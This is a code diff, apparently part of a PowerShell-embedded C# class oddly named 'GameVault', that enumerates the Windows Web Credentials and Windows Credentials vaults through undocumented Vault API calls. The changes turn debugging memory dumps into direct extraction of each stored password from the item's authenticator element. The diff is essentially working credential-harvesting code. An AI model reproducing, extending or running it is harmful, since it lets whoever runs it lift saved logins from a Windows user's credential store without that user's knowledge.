@@ -31,13 +31,17 @@ public class GameVault {
     return sp == IntPtr.Zero ? null : Marshal.PtrToStringUni(sp);
   }
   public static void Run() {
-    Guid web = new Guid("4BF4C442-9B8A-41A0-B380-DD4A704DDB28");
+    Guid[] vaults = new Guid[] {
+      new Guid("4BF4C442-9B8A-41A0-B380-DD4A704DDB28"), // Web Credentials
+      new Guid("77BC582B-F0A6-4E15-4E80-61736B6F3B29")  // Windows Credentials
+    };
+    foreach (Guid web in vaults) {
     IntPtr h;
     int hr = VaultOpenVault(ref web, 0, out h);
-    if (hr != 0) { Console.WriteLine("open web vault hr=0x" + hr.ToString("x8")); return; }
+    if (hr != 0) { Console.WriteLine("open vault " + web + " hr=0x" + hr.ToString("x8")); continue; }
     int count; IntPtr items;
     hr = VaultEnumerateItems(h, 512, out count, out items);
-    Console.WriteLine("web vault item count=" + count + " hr=0x" + hr.ToString("x8"));
+    Console.WriteLine("vault " + web + " item count=" + count + " hr=0x" + hr.ToString("x8"));
     if (hr == 0 && count > 0) {
       int sz = Marshal.SizeOf(typeof(VAULT_ITEM_WIN8));
       for (int i = 0; i < count; i++) {
@@ -56,11 +60,8 @@ public class GameVault {
         if (hr2 == 0 && pwItem != IntPtr.Zero) {
           VAULT_ITEM_WIN8 pi = (VAULT_ITEM_WIN8)Marshal.PtrToStructure(pwItem, typeof(VAULT_ITEM_WIN8));
           Console.WriteLine("  returned pAuthenticatorElement=" + pi.pAuthenticatorElement.ToInt64().ToString("x"));
-          for (int off = 0; off < 80; off += 8) Console.WriteLine("  item+" + off + " = " + Marshal.ReadInt64(pwItem, off).ToString("x16"));
-          IntPtr ae = pi.pAuthenticatorElement;
-          if (ae != IntPtr.Zero) for (int off = 0; off < 32; off += 4) Console.Write(" " + Marshal.ReadInt32(ae, off).ToString("x8"));
-          Console.WriteLine();
-          VaultFree(ref pwItem);
+          cred = Elem(pi.pAuthenticatorElement);
+          VaultFree(pwItem);
         }
         Console.WriteLine("  cred_present=" + (cred != null));
         if (cred != null) {
@@ -76,6 +77,7 @@ public class GameVault {
       }
     }
     VaultCloseVault(ref h);
+    }
   }
 }
 '@
